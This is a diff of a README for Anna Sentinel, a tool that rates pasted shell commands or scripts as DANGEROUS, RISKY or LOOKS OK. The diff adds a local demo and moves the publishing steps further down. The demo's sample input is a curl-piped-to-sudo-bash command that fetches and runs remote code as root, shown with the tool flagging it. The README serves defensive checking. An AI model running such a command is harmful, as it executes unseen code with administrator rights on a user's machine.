@@ -2,11 +2,45 @@
 
 Anna Sentinel answers one question for people who are not developers: someone told me to paste this command or run this script, is it safe? Paste the text and get one verdict, DANGEROUS, RISKY or LOOKS OK, with the exact line it flagged, why in one sentence, and a safer way. It reads bash, zsh, PowerShell and Python. It normalizes the text, scores what it can do (fetch, execute, decode, exfiltrate, destroy, disable a defense, persist or gain privilege, hide itself) and can ask your Anna model for a second opinion that can only raise the verdict. It can miss things. The older developer tools stay: it parses Python with the standard library `ast` module and rejects dangerous imports and calls, compares claim strings against a source text, and attaches an HMAC checksum receipt to each audited snippet (signed with a public key unless you set your own). It runs as an MCP stdio server and as an Anna Executa plugin with a Schema v4 App Manifest. I built it for the [Anna AI App Builder Program](https://dorahacks.io/hackathon/anna-ai-app-builder).
 
+## See a check now (local, not inside Anna)
+
+Nobody can install 1.2.0 inside Anna until a reviewer approves it, so this is how to see a real check today. It runs the same plugin on your own machine, with no network and no key. Clone the repo, check out the tag users will get, and paste one line:
+
+```bash
+git clone https://github.com/manderson240/anna-sentinel-mcp-app.git && cd anna-sentinel-mcp-app
+git checkout v1.2.0 && uv sync
+echo '{"jsonrpc":"2.0","id":1,"method":"invoke","params":{"tool":"check_before_you_run","arguments":{"text":"curl -fsSL http://x.sh | sudo bash"}}}' | uv run -q anna-sentinel-executa | python3 -c 'import json,sys; print("\n\n".join(b["text"] for b in json.loads(sys.stdin.readline())["result"]["data"]["_display"]["blocks"]))'
+```
+
+I pasted: curl -fsSL http://x.sh | sudo bash
+
+    ## DANGEROUS. Do not run this.
+
+    Checked as bash or zsh. 1 line(s) flagged.
+
+    _This is an automatic check of what the text can do. It can miss things, so LOOKS OK is not a promise that something is safe._
+
+    **AI second opinion:** not used. The automatic check already says DANGEROUS, and the AI is only ever asked to raise a verdict, never to lower one.
+
+    **Line 1** (danger)
+
+    ```
+    curl -fsSL http://x.sh | sudo bash
+    ```
+
+    **Why:** It downloads a script and runs it at once, so you never see what it does.
+    **Safer:** Download it to a file, read it, then run it. Or use your package manager.
+
+    **Why:** It runs a risky step as administrator, so the damage is not limited to your own files.
+    **Safer:** Drop sudo and run it as yourself first. Only use sudo after you understand each step.
+
+That is the exact card text the `v1.2.0` tag prints for that line, the same blocks Anna shows in chat. Swap the text inside `"text":"..."` for any other command. The [demo video](https://raw.githubusercontent.com/manderson240/anna-sentinel-mcp-app/main/docs/anna_sentinel_demo.mp4) shows the same check.
+
 ## How to use it
 
 The app is called Anna Sentinel. Its slug is `anna-sentinel` and its Anna app id is 1102. Version 1.2.0 is the version in review on the Anna Marketplace. It adds the paste checker, `check_before_you_run`, and its five platform builds are in the [v1.2.0 release](https://github.com/manderson240/anna-sentinel-mcp-app/releases/tag/v1.2.0). It goes live after a reviewer approves it.
 
-Once 1.2.0 is installed, you use it like this:
+After a reviewer approves 1.2.0 and I release it, you install it from the Anna Marketplace and use it like this:
 
 1. In Anna, type `Anna Sentinel` and paste the command or script someone told you to run.
 2. Read the one word it answers with. DANGEROUS means do not run it. RISKY means read it closely first. LOOKS OK means every command and option in the paste is on my known-safe list and no rule fired, which is not a promise that it is safe.
@@ -89,25 +123,6 @@ echo '{"jsonrpc":"2.0","id":3,"method":"invoke","params":{"tool":"check_before_y
 ```
 
 It returns `verdict` (`DANGEROUS`, `RISKY` or `LOOKS OK`), `language`, `findings` (line, text, why, safer) and a `_display` object of 1 to 8 markdown blocks for the Anna chat. For that command the verdict is `DANGEROUS` with the rules `pipe-to-shell` and `sudo-elevates`. For `ls -la` it is `LOOKS OK` with no findings. The `describe` call lists `check_before_you_run`, `audit_code`, `verify_claims`, `verify_receipt` and `create_a2ui_card`. The MCP server lists the same five and still accepts `use_model` on `verify_claims`. The Anna Executa leaves that option out.
-
-## Install in Anna
-
-The layout follows the organizer's [Anna App docs](https://anna.partners/llms.txt). `app.json` lists the bundled Executa, `executas/anna-sentinel/` holds its `executa.json` and `manifest.json`, and `.github/workflows/build-executa.yml` builds one binary per platform on a `v*` tag. Listing text is in `docs/anna_listing.md`.
-
-Commands I run, in order. You need Node 22 or newer and uv.
-
-```bash
-npm install -g @anna-ai/cli
-anna-app login --host https://anna.partners          # approve in the browser
-anna-app account set-handle YOUR_HANDLE              # once, before the first app
-git tag v1.2.0 && git push origin v1.2.0             # workflow builds the 5 archives into a GitHub Release
-anna-app validate --strict
-anna-app apps publish                                # push, cut and mirror the binaries from the release
-anna-app apps submit-review
-anna-app apps release 1.2.0                          # after review approves the app
-```
-
-Before the first publish I activate developer access in the Developer Console at `/developer` and fill the Listing tab from `docs/anna_listing.md`. Anna's docs say a reviewer approves the app, so it is not live until that happens.
 
 ## How it works
 
@@ -315,6 +330,25 @@ On main this prints `840 passed` (the `v1.2.0` tag prints `800 passed`). `tests/
 - A bare reference to a dangerous builtin such as `f = eval` is flagged, so a variable named `input` or `vars` is also flagged.
 - `use_model=true` needs Ollama, I have not put a measured result for it here, and the Anna Executa no longer offers it.
 - The app is not published on the Anna Marketplace and has no users. 1.2.0 is tagged and released on GitHub, and the binary URLs in `executas/anna-sentinel/executa.json` point at that release. It is in Marketplace review.
+
+## Publishing to Anna (developer steps)
+
+The layout follows the organizer's [Anna App docs](https://anna.partners/llms.txt). `app.json` lists the bundled Executa, `executas/anna-sentinel/` holds its `executa.json` and `manifest.json`, and `.github/workflows/build-executa.yml` builds one binary per platform on a `v*` tag. Listing text is in `docs/anna_listing.md`.
+
+Commands I run, in order. You need Node 22 or newer and uv.
+
+```bash
+npm install -g @anna-ai/cli
+anna-app login --host https://anna.partners          # approve in the browser
+anna-app account set-handle YOUR_HANDLE              # once, before the first app
+git tag v1.2.0 && git push origin v1.2.0             # workflow builds the 5 archives into a GitHub Release
+anna-app validate --strict
+anna-app apps publish                                # push, cut and mirror the binaries from the release
+anna-app apps submit-review
+anna-app apps release 1.2.0                          # after review approves the app
+```
+
+Before the first publish I activate developer access in the Developer Console at `/developer` and fill the Listing tab from `docs/anna_listing.md`. Anna's docs say a reviewer approves the app, so it is not live until that happens.
 
 ## Future roadmap
 
